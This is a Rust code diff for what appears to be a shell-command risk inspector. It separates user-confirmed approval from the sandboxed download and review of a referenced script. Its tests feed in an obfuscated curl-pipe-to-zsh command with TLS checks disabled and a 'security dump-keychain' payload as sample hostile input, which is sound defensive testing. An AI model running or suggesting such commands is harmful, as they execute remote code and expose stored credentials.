@@ -112,41 +112,63 @@ pub(super) fn review(bytes: &[u8]) -> Option<Inspection> {
     })
 }
 
-fn inspect_with(
+pub struct Approved {
+    url: String,
+    original_code: i32,
+}
+
+fn approve_with(
     report: &Report,
     sandbox: bool,
     confirm: impl FnOnce(&str) -> bool,
-    fetch: impl FnOnce(&str) -> Option<Vec<u8>>,
-) -> Option<Inspection> {
+) -> Option<Approved> {
     let url = report.target()?;
     if !sandbox || !confirm(url) {
         return None;
     }
-    let result = fetch(url).as_deref().and_then(review).map(|mut result| {
-        if report.code() > result.code {
-            result
-                .summary
-                .push_str("\n\nThe original command still carries the higher risk rating.");
-        }
-        result.code = result.code.max(report.code());
-        result
-    });
-    Some(result.unwrap_or_else(||Inspection{
-        summary:"Inspection inconclusive\nCould not retrieve a UTF-8 script of up to 256 KiB over direct HTTPS. Private destinations, TLS errors and redirects are blocked.".to_string(),
-        code:report.code().max(10),view:Value::Null,export:json!({"status":"inconclusive"}),markdown:"\n## Inspection inconclusive\n".to_string()
-    }))
+    Some(Approved {
+        url: url.to_owned(),
+        original_code: report.code(),
+    })
+}
+
+impl Approved {
+    pub fn run(self) -> Inspection {
+        self.run_with(download)
+    }
+
+    fn run_with(self, fetch: impl FnOnce(&str) -> Option<Vec<u8>>) -> Inspection {
+        let result = fetch(&self.url)
+            .as_deref()
+            .and_then(review)
+            .map(|mut result| {
+                if self.original_code > result.code {
+                    result
+                        .summary
+                        .push_str("\n\nThe original command still carries the higher risk rating.");
+                }
+                result.code = result.code.max(self.original_code);
+                result
+            });
+        result.unwrap_or_else(|| Inspection {
+            summary: "Inspection inconclusive\nCould not retrieve a UTF-8 script of up to 256 KiB over direct HTTPS. Private destinations, TLS errors and redirects are blocked.".to_string(),
+            code: self.original_code.max(10),
+            view: Value::Null,
+            export: json!({"status":"inconclusive"}),
+            markdown: "\n## Inspection inconclusive\n".to_string(),
+        })
+    }
 }
 
 pub fn inspect(report: &Report) -> Option<Inspection> {
-    inspect_with(
-        report,
-        unsafe { sandbox_active() },
-        |url| {
-            let url = CString::new(url).expect("validated ASCII URL");
-            unsafe { confirm_inspection(url.as_ptr()) }
-        },
-        download,
-    )
+    approve(report).map(Approved::run)
+}
+
+pub fn approve(report: &Report) -> Option<Approved> {
+    approve_with(report, unsafe { sandbox_active() }, |url| {
+        let url = CString::new(url).expect("validated ASCII URL");
+        unsafe { confirm_inspection(url.as_ptr()) }
+    })
 }
 
 #[cfg(test)]
@@ -160,15 +182,11 @@ mod tests {
             check(r#"true && cur""l -SsLfk --compressed "https://get.invalid/a" | zsh"#).target(),
             Some("https://get.invalid/a")
         );
-        assert!(inspect_with(&report, false, |_| panic!(), |_| panic!()).is_none());
-        assert!(inspect_with(&report, true, |_| false, |_| panic!()).is_none());
-        let inspected = inspect_with(
-            &report,
-            true,
-            |url| url == "https://get.invalid/test",
-            |_| Some(b"security dump-keychain".to_vec()),
-        )
-        .unwrap();
+        assert!(approve_with(&report, false, |_| panic!()).is_none());
+        assert!(approve_with(&report, true, |_| false).is_none());
+        let inspected = approve_with(&report, true, |url| url == "https://get.invalid/test")
+            .unwrap()
+            .run_with(|_| Some(b"security dump-keychain".to_vec()));
         assert_eq!(inspected.code, 11);
         let summary = inspected.summary;
         assert!(
